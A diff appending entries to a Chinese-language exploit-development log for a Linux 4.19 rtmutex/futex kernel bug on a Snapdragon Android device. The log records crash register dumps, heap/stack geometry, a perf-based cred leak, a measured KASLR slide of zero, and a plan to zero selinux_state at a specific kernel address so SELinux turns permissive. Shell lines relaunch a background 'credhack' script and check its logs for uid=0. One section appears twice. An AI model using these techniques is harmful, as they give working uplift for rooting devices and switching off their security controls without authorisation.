@@ -11114,3 +11114,134 @@ KP2176 (08:53:52) / KP2177 (08:56:02) / KP2178 (08:57:52)：
   ② 若出现 +0x30/+0x14 之类，说明 pi_tree 的 erase 也参与进来（buf+0x98/A0/A8 被涂成 0 但
      RB_EMPTY_NODE(&waiter->pi_tree) 判定为非空 ⇒ 需要把 pi_tree.pc 写成 &pi_tree 自身或让它提前返回）。
 ```
+
+## A688（round 1295）检索：4.19 Qualcomm 同代移植的关键结论
+```
+来源1：https://github.com/ccp-p/ghostlock-cve-2026-43499-4.19-k40
+  （Redmi K40 / alioth / 4.19.157-perf-g9607d8651312 / Snapdragon 870 sm8250-ac —— 与我们 SM8250 同代）
+  · 4.19 是 EOL，**没有官方 backport ⇒ 4.19.157 受影响**（对我们有利：说明本机 4.19.113 同样可打）
+  · 该 build 开了 CONFIG_STATIC_USERMODEHELPER=y ⇒ modprobe 路线不可用，
+    **主路径是 direct cred patching**（与我们"写 cred->uid"的目标一致）
+  · 成功判据日志：`uid_before=... uid_after=0 ... selinux=1->0`  ⇒ 他们同时把 SELinux 关掉
+  · 4.19 差异：无 selinux_blob_sizes ⇒ 直接 cred->security（SELINUX_CRED_BLOB_OFF=0）；
+    无 /dev/ashmem 前缀；kmalloc 只有 NORMAL/RECLAIM/DMA 三种 cache
+  · 他们的写原语是 **pipe physrw**（phys RW 安装后再改 creds），不是我们这条栈印章路线
+来源2：https://github.com/173808933/cve-2026-43499-419-poc/blob/main/docs/01-vulnerability.md
+  （Linux 4.19.157 的 rtmutex.c + futex.c 逐行分析，可作我们 4.19.113 的对照）
+来源3：https://sploitus.com/exploit?id=11A1A346-F621-5322-A77B-D6A288801F5C
+  · 明确指出 pselect/setsockopt 栈印章路线在**某些设备上"结构上不可行"**：
+    要求 stale waiter 的 tree_entry(o=0x00-0x10) 被用户可控数据覆盖；
+    该设备全扫描 1254 次仍未命中。
+  ⇒ 对照我们：KP2269 已经**实证**我们的 tree_entry 可被覆盖（pc=0xdead0000 落到 waiter+0），
+    所以这条路线在本机是可行的，只是需要 A687 的 SP 对齐。
+```
+
+## A689（round 1295）★★ 纠正 A687：**不对齐的原始几何本来就是对的**，FUT_PAD 反而把它推离
+```
+【A/B 实测】
+  开 G12_FUT_PAD=0x6C0（两 SP 完全相同）：30 分钟内 0 次 leaf 落地，
+      erase 全部停在 +0x20，x8(rb_left)=0x80 / x9(rb_right)=0x20c（都不是我们的值）
+  关掉 FUT_PAD（SP 相差 0x6E0）：
+      KP2332 (15:55:21) fault=00000000dead0010 WnR=0 pc=rb_erase_cached+0x174
+      ⇒ pc 正是我们写在 buf+0x80 的毒值 ⇒ leaf 分支被走到、tree_entry = buf+0x80 再次确认
+【结论（实证）】
+  waiter = T_ss − 0x190，而 T_fut = T_ss + 0x6E0 ⇒ **D_futex = 0x870**（futex 链比 setsockopt 链深 0x870）。
+  也就是说：0x6E0 的"用户态深度差"恰好补偿了两条内核链的深度差，两者相遇处正是 buf+0x80。
+  ⇒ A687 的"对齐"是把 waiter 抬高 0x700，反而离开印章。**FUT_PAD 默认必须关闭**。
+【仍未解决的真问题】
+  同一个 node（x0 = sb+0x3ce0）有时是我们的涂写（pc=毒值、rb_left=rb_right=0），
+  有时却是 rb_left=0x80 / rb_right=0x20c 的残值 —— 说明**涂写本身是概率性的**，
+  而不是"几何错"。两类落地的比例：2 次 leaf / 十余次 +0x20。
+★ 下一步（A690）：用已部署的 G12_LEAFZERO2_PROBE2 三假设判别
+  （buf+0x68/0x80/0x98 各放不同毒值 0xdead0200/0xdead0100/0xdead0300，相邻字段置 0），
+  看落地 fault 是 dead0210 / dead0110 / dead0310 —— 直接读出 tree_entry 的真实槽位，
+  同时检验"是否存在第二个 erase（pi_tree）也在同一地址附近"。
+```
+
+## A691（round 1296）★★★ 斜坡标定成功：几何 shift=0 被完整证实
+```
+【配置】G12_RAMPPROBE：buf+0x80+8k = 0xdead0000+8k（跳过 k=1=0x88，那是 MCAST 的 gf_fmode）
+【实测 KP2340 (16:16:38)】
+  fault=00000000dead0010  WnR=1  pc=rb_erase_cached+0x80
+  x0(node) = ffffff802e37bce0  (= waiter, sb+0x3ce0)
+  x1(root) = ffffff802e37bc98  (= 假锁, buf+0x38)
+  x8(rb_left) = 0xdead0010     ← buf+0x90 的值（k=2）
+  x9 = 0xdead0000              ← 注意：+0x7c `ands x9,x10,#~3` 覆盖了 x9，x10=node->pc=buf+0x80
+【推导（完全自洽，shift=0）】
+  node->pc      = buf+0x80 = 0xdead0000 ✓
+  node->rb_right= buf+0x88 = 0（被跳过、留 0）✓ ⇒ +0x1c cbz x9 命中 ⇒ 走 +0x78 单子分支
+  node->rb_left = buf+0x90 = 0xdead0010 ✓ ⇒ +0x80 `str x10,[x8]` 写 0xdead0010 ⇒ fault WnR=1 ✓
+⇒ **印章三个字段全部落在 waiter+0 / +8 / +0x10，几何正确、涂写完整。**
+  之前 348 次里只有 2 次干净落地，不是几何错，而是**落地概率**问题；而本次（无 LEAK_X8_EARLY 的
+  probe-shape 配置）第 4 次开机就完整落地 ⇒ 强烈提示 G12_LEAK_X8_EARLY（perf 采样）在压制落地。
+★ 下一步（A692）：在不带 perf 泄漏的前提下取得 cred —— 思路：**cred 是进程级共享的**，
+   可以在与盖章无关的线程（main/trig）里泄漏，因此试着把泄漏从"盖章前的主线程同步执行"
+   改为"与盖章并行的另一线程"，或改用 G12_LEAK_X8（同调用路径的晚泄漏）。
+```
+
+## A692（round 1296）落地率对照：probe-shape（无 perf 泄漏）远高于 LEAFZERO2（有泄漏）
+```
+【probe-shape（G12_RAMPPROBE，无 LEAK_X8）】约 6 次开机内出现 **2 次完整涂写**
+  KP2340 (16:16:38) fault=00000000dead0010 WnR=1 @ rb_erase_cached+0x80
+  KP2342 (16:23:13) 同上签名
+【LEAFZERO2 + LEAK_X8】同期十余次开机：KP2343/2344 均为 +0x20 且 x8/x9 为随机残值
+  ⇒ 完整涂写 0 次（注意：leaf-zero 若成功落地是"干净返回"，不会留 KP，
+     所以"没 KP"也可能是落地但 cred 地址不对；但 uid 没变 ⇒ 至少 cred 不对或没落地）
+【结论（强提示，非定论）】perf 采样式 cred 泄漏（G12_LEAK_X8 / _EARLY）显著压低完整涂写率。
+★ 下一步（A693）：把泄漏与盖章彻底解耦 —— 泄漏放在**另一个线程**并在盖章**之前很久**就完成
+  （cred 是进程级共享的，任一泄漏到即对全进程有效），盖章线程完全不参与 perf。
+```
+PIDS=$(ps -eo pid,args | awk -v me=$$ '$1!=me && /tmp.root.run_credha/ {print $1}'); for p in $PIDS; do kill -9 "$p" 2>/dev/null; done; sleep 1
+setsid nohup bash tmp/root/run_credhack.sh 500 >/dev/null 2>&1 < /dev/null &
+sleep 2; ps -eo pid,etime,args | awk '$0 ~ /tmp.root.run_credha/ && $1 != "'$$'"' | head -1
+sleep 60; echo "--- 10 分钟一轮 ---"; sleep 540; date '+%H:%M:%S'
+echo "=== 判据B ==="; grep -aE "fv-HIT|trig-verify uid=0|WATCH-UID0" tmp/root/credhack_attempts.log|tail -2
+echo "=== KP 尾 4 ==="; grep -a "^KP " tmp/root/credhack_attempts.log|tail -4|sed 's/ pc : / | /'
+
+## A692（round 1296）落地率对照：probe-shape（无 perf 泄漏）远高于 LEAFZERO2（有泄漏）
+```
+【probe-shape（G12_RAMPPROBE，无 LEAK_X8）】约 6 次开机内出现 2 次完整涂写
+  KP2340 (16:16:38) fault=00000000dead0010 WnR=1 @ rb_erase_cached+0x80
+  KP2342 (16:23:13) 同上签名
+【LEAFZERO2 + LEAK_X8】同期十余次开机：KP2343/2344 均为 +0x20 且 x8/x9 为随机残值
+  ⇒ 完整涂写 0 次
+【结论（强提示）】perf 采样式 cred 泄漏（G12_LEAK_X8/_EARLY）显著压低完整涂写率。
+★ 下一步（A693）：泄漏与盖章彻底解耦 —— 泄漏放在另一线程、且远早于盖章完成
+  （cred 进程级共享，任一泄漏到即对全进程有效），盖章线程完全不参与 perf。
+```
+
+## A699（round 1347）★★★ 泄漏质量质变：采样窗口内必须让"我们"在跑 getuid
+```
+【问题】leak_cred_x8() 直接调 collect(rs,N,7)，而 **G12_GU_SAMPLE 的自旋线程是在另一个泄漏函数里启的**，
+  采样期间没有任何线程在跑 getuid ⇒ x8 采到的是别的任务的 cred ⇒ 写进去当然毫无效果。
+【修法】在 collect() 前后起 4 个 gu_thread（getuid 自旋），采完停掉。
+【实测（同一设备，前后对比）】
+  修前: x8stat n=6976  nv=3  best votes=812   (11.6%)
+  修后: x8stat n=14563 nv=3-7 best votes=8175 (56%) / 7402(51%) / 7882(54%)
+  ⇒ 票王占比从 11.6% 升到 50%+ ⇒ 票王极可能就是本进程的 cred。
+【另测】带 perf 泄漏的配置里，14 次开机出现 2 次完整涂写（+0x174 计数 4→8）
+  ⇒ **落地率约 14%，并没有被泄漏压制**（推翻了 A692 的猜测）。
+【当前状态】LEAFZERO2 已按票王武装（tgt=cred+4），等一次完整落地 ⇒ uid=0。
+```
+
+## A701-A703（round 1347）★★★ KASLR 实测为 0；改打 selinux_state（不需要 cred）
+```
+【来源】https://github.com/IcySakura/PhantomSU —— 同一内核 4.19.113-27095354 (SM-G986U1)，
+  已实测 uid=0（A55_ROOT_PROOF）。其配方：perf KASLR 泄漏 → ashmem fops 页保持 → g49 假锁/树 →
+  route=taskwork-native-setexec-shell-root；R5 用 AVC-node 拿有效 permissive。
+  地址：MISC=BASE+0x2CE51E8，INIT_TASK=BASE+0x2BAF9C0（= 我们符号表 init_task 0xffffff800ac2f980 ✓ 同一 BASE）
+【本机 KASLR 实测（G12_LEAK_KASLR，collect mode0 + el0_svc 热锚点）】
+  kaslr n=14563 score=42080 slide=0 base=ffffff8008080000
+  kaslr n=14055 score=40735 slide=0 base=ffffff8008080000
+  ⇒ **slide=0，KASLR 关闭，静态地址有效**（A673 那次写 0xffffff800ac2dfd0 失败是因为该页只读，不是 KASLR）
+【新靶：selinux_state】
+  本机 selinux_init 反汇编：adrp x19,0xffffff800c52f000; memset(x19,0,0x20); strb w8,[x19,#2]
+  ⇒ selinux_state = 0xffffff800c52f000（.bss，内核自己在 boot 时写过 ⇒ 可写），enforcing@+1
+  leaf-zero：pc = selinux_state-8 = 0xffffff800c52eff8
+    +0x174 读 *(0xffffff800c52f008)（同页，可读）
+    +0x180 写 *(0xffffff800c52f000)=0 ⇒ disabled=0, **enforcing=0** ⇒ getenforce 变 Permissive
+    +0x2f8 ret（干净返弹）
+  ⇒ **完全不需要 cred 泄漏**，绕开了卡了很久的那一环。
+【已武装验证】每轮日志：lz-sel-kaslr pc=ffffff800c52eff8 tgt=ffffff800c52f000
+★ 现在只等一次完整落地（实测落地率约 14%）⇒ getenforce 应为 Permissive（判据 B）。
+```
